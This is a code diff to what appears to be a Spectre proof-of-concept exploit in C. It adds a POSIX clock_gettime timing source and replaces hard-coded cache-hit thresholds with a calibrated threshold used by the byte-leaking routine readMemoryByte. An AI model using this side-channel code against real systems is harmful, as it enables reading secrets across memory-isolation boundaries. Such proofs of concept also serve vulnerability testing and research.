@@ -20,6 +20,9 @@
 #if defined USE_THREAD_COUNTER
 #include <pthread.h>
 #endif
+#if defined USE_POSIX_COUNTER
+#include <time.h>
+#endif
 
 /********************************************************************
 Victim code.
@@ -132,7 +135,6 @@ static inline uint64_t timed_read(volatile uint8_t *addr) {
 #elif defined USE_THREAD_COUNTER
 
 volatile uint64_t counter = 0;
-uint64_t miss_min = 0;
 void *inc_counter(void *a) {
 #ifdef THREAD_MIGRATION
     cpu_set_t cpuset;
@@ -176,35 +178,69 @@ retry_read:
     return delta;
 }
 
-uint64_t measure_latency() {
-    uint64_t ns;
-    uint64_t min = 0xFFFFF;
+#elif defined USE_POSIX_COUNTER
 
-    for (int r = 0; r < 300; r++) {
-        flush(&array1[0]);
-        ns = timed_read(&array1[0]);
-        if (ns < min) min = ns;
-    }
+static void timespec_subtract (struct timespec *result, struct timespec *end, struct timespec *start)
+{
+  result->tv_sec = end->tv_sec - start->tv_sec;
+  result->tv_nsec = end->tv_nsec - start->tv_nsec;
+}
 
-    return min;
+static uint64_t timed_read(volatile uint8_t *addr) {
+    uint64_t delta;
+    struct timespec tp_s, tp_e, tp_d;
+    int junk = 0;
+
+    clock_gettime(CLOCK_REALTIME, &tp_s);
+    junk = *addr;
+    clock_gettime(CLOCK_REALTIME, &tp_e);
+    timespec_subtract(&tp_d, &tp_e, &tp_s);
+    delta =
+        (uint64_t) ((tp_d.tv_sec * 1000000000ULL) + tp_d.tv_nsec);
+
+    return delta;
 }
 #endif
+
+uint64_t latency_threshold;
+uint64_t measure_latency(void) {
+    uint64_t ns;
+    uint64_t min, max;
+    uint32_t junk;
+    volatile uint8_t *ptr = &array1[0];
+
+#define NR_MEASUREMENTS 1000000
+    ns = 0;
+    for (int r = 0; r < NR_MEASUREMENTS; r++) {
+        flush(&array1[0]);
+        ns += timed_read(&array1[0]);
+    }
+#ifdef VERBOSE
+    printf("cumulating %llu cycles for max measurements \n", ns);
+#endif
+    max = ns / NR_MEASUREMENTS;
+
+    ns = 0;
+    for (int r = 0; r < NR_MEASUREMENTS; r++) {
+        junk &= *ptr;
+        ns += timed_read(ptr);
+    }
+
+#ifdef VERBOSE
+    printf("cumulating %llu cycles for min measurements\n", ns);
+#endif
+    min = ns / NR_MEASUREMENTS;
+#ifdef VERBOSE
+    printf("Latency: max %llu, min %llu\n", max, min);
+#endif
+    return (max - min)/8 + min;
+}
 
 /********************************************************************
 Analysis code
 ********************************************************************/
 /* assume cache hit if time <= threshold */
-#ifdef USE_THREAD_COUNTER
-#define CACHE_HIT_THRESHOLD miss_min
-#elif defined USE_CPU_COUNTER
-#ifdef __arm__
-#define CACHE_HIT_THRESHOLD 20
-#else
-#define CACHE_HIT_THRESHOLD 80
-#endif
-#else
-#error "A method to read the side channel is required !"
-#endif
+#define CACHE_HIT_THRESHOLD latency_threshold
 /* Report best guess in value[0] and runner-up in value[1] */
 void readMemoryByte(size_t malicious_x, uint8_t value[2], int score[2]) {
   static int results[256];
@@ -284,6 +320,8 @@ int main(int argc,
   printf("Using hardware CPU counters to estimate timing\n");
 #elif defined USE_THREAD_COUNTER
   printf("Using counting thread to estimate timing\n");
+#elif defined USE_POSIX_COUNTER
+  printf("Using posix counter to estimate timing\n");
 #endif
 
   if (access(SPECTRE_SECRET_FILE, R_OK) != -1) {
@@ -350,16 +388,15 @@ int main(int argc,
     // let the bullets fly a bit ....
   while (counter < 10000000);
     __sync_synchronize();
+#endif
 
 retry:
-  miss_min = measure_latency();
-  if (miss_min == 0) {
+  latency_threshold = measure_latency();
+  if (latency_threshold == 0) {
         fprintf(stderr, "Unreliable access timing\n");
         goto retry;
   }
-  miss_min -= 1;
-  printf("Cache hit estimation estimated at %d thread counter loops\n", miss_min);
-#endif
+  printf("Cache hit threshold estimated at %llu counter ticks\n", latency_threshold);
 
   printf("Reading %d bytes:\n", len);
   while (--len >= 0) {
